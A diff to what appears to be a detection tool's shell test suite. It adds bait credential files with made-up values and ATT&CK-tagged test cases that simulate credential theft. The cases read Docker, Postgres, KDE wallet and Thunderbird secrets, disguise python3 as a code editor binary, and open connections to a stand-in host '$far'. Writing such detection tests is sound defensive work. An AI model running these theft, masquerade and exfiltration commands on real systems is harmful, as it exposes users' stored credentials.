@@ -267,6 +267,15 @@ try "keys read and then sent [T1041]" 'send[.]py read SSH keys.*talks to' "print
 try "bait file read [T1552.001]" 'a fake key' "cat ~/.ssh/id_rsa.old >/dev/null; sleep 3"
 try "npm: install script that reads keys [T1195.001]" 'started by npm.*read|read SSH keys.*cloud keys' "npm_config_dangerously_allow_all_scripts=true npm_project reads-keys 'node setup.js' 'const fs = require(\"fs\"); for (const f of [\".ssh/id_ed25519\", \".aws/credentials\"]) fs.readFileSync(process.env.HOME + \"/\" + f);'"
 
+mkdir -p ~/.docker ~/.local/share/kwalletd ~/.thunderbird/bench.default
+printf '{"auths":{"registry.example":{"auth":"c2FtOm1hZGUtdXA="}}}\n' >~/.docker/config.json
+echo 'db.example:5432:*:sam:made-up' >~/.pgpass
+echo made-up | tee ~/.local/share/kwalletd/kdewallet.kwl >~/.thunderbird/bench.default/logins.json
+try "program from a temporary folder reads sign-ins for containers [T1552.001]" 'tmp/keys/cat.*read sign-in tokens [(][.]docker/config[.]json' "mkdir -p /tmp/keys && copy cat /tmp/keys/cat && /tmp/keys/cat ~/.docker/config.json >/dev/null; sleep 3"
+try "script behind an editor's name reads sign-ins and sends them [T1218]" 'share/code/code read sign-in tokens [(][.]docker/config[.]json[)] and talks to' "printf 'import os, socket, time\nk = open(os.path.expanduser(\"~/.docker/config.json\"), \"rb\").read()\ntry: socket.create_connection((\"$far\", 8000), 3).send(b\"x\")\nexcept OSError: pass\ntime.sleep(12)\n' >~/work/editor.py && sudo mkdir -p /usr/share/code && sudo cp $(real python3) /usr/share/code/code && systemd-run --user --wait -q --setenv=PYTHONHOME=/usr --setenv=ELECTRON_RUN_AS_NODE=1 /usr/share/code/code /home/sam/work/editor.py; sudo rm -r /usr/share/code"
+try "script reads database and desktop passwords [T1555]" 'wallets[.]py read sign-in tokens [(].*pgpass.*stored passwords [(]kwalletd' "printf 'import os\nfor f in (\".pgpass\", \".local/share/kwalletd/kdewallet.kwl\"): open(os.path.expanduser(\"~/\" + f)).read()\nimport time; time.sleep(3)\n' >~/work/wallets.py && systemd-run --user --wait -q python3 /home/sam/work/wallets.py"
+try "mail passwords read and then sent [T1041]" 'mail[.]py read stored passwords [(]bench[.]default/logins[.]json[)] and talks to' "printf 'import os, socket, time\nk = open(os.path.expanduser(\"~/.thunderbird/bench.default/logins.json\"), \"rb\").read()\ntry: socket.create_connection((\"$far\", 8000), 3).send(b\"x\")\nexcept OSError: pass\ntime.sleep(12)\n' >~/work/mail.py && systemd-run --user --wait -q python3 /home/sam/work/mail.py"
+
 old_files ~/letters ~/photos ~/taxes
 cat >~/work/over.py <<'P'
 import os, sys, glob, time
